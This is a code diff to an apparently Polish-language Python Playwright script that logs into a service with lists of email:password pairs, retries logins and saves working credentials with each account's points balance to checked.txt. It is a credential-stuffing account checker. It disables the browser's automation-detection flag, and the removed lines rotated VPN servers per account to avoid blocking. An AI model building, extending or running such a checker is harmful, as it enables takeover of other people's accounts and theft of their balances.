+    print(f"[INFO] Konta: {len(accounts)}")
+    print(f"[INFO] Priorytet: FI, NL (70% wyborów)\n")
+
+    results: List[Tuple[str, str, str, Optional[str], int, float]] = []
 
     with sync_playwright() as p:
         browser = p.chromium.launch(
             headless=HEADLESS,
-            slow_mo=SLOW_MO_MS,
+            slow_mo=SLOW_MO,
             args=[
                 "--disable-blink-features=AutomationControlled",
                 "--disable-dev-shm-usage",
                 "--no-sandbox",
-                f"--window-size={VIEWPORT_WIDTH},{VIEWPORT_HEIGHT}",
+                f"--window-size={VIEWPORT['width']},{VIEWPORT['height']}",
             ],
         )
 
-        for i, (email, pwd) in enumerate(accounts):
-            progress.update(task, description=f"[cyan]VPN: {email}")
-            if not switch_mullvad_server():
-                errors.append(f"{email} | VPN failed")
-                results.append((email, pwd, "ERROR", "VPN failed"))
-                progress.update(task, advance=1)
-                continue
+        for i, (email, pwd) in enumerate(accounts, 1):
+            print(f"\n── Konto {i}/{len(accounts)}: {email} ──")
+            t0 = time.time()
+            status, detail, tries = login_with_retry(browser, email, pwd)
+            elapsed = time.time() - t0
+            results.append((email, pwd, status, detail, tries, elapsed))
 
-            progress.stop()
-            status, detail = login_and_get_points(browser, email, pwd)
-            progress.start()
-
-            results.append((email, pwd, status, detail))
-            if status != "SUCCESS":
-                errors.append(f"{email} | {status}: {detail}")
-            progress.update(task, advance=1, description=f"[cyan]{i+1}/{len(accounts)} | {email}")
+            if status == "SUCCESS":
+                print(f"[INFO]   ✓ SUCCESS | {detail} pkt | {elapsed:.1f}s")
+            elif status == "FAIL":
+                print(f"[FAIL]   {detail} | {elapsed:.1f}s")
+            else:
+                print(f"[ERROR]  {detail} | {elapsed:.1f}s")
 
         browser.close()
 
     out = []
-    for email, pwd, status, detail in results:
+    for email, pwd, status, detail, _, _ in results:
         if status == "SUCCESS":
             out.append(f"{email}:{pwd} | VALUE: {detail}")
         elif status == "FAIL":
@@ -556,9 +650,13 @@ def main():
             out.append(f"{email}:{pwd} | ERROR")
 
     Path("checked.txt").write_text("\n".join(out), encoding="utf-8")
+
+    errors = [f"{e} | {s}: {d}" for e, _, s, d, _, _ in results if s != "SUCCESS"]
     if errors:
         Path("errors.log").write_text("\n".join(errors), encoding="utf-8")
-    print("\n✅ Zakończono.")
+
+    print_summary(results)
+    print(f"\n✅ Wyniki: checked.txt")
 
 
 if __name__ == "__main__":
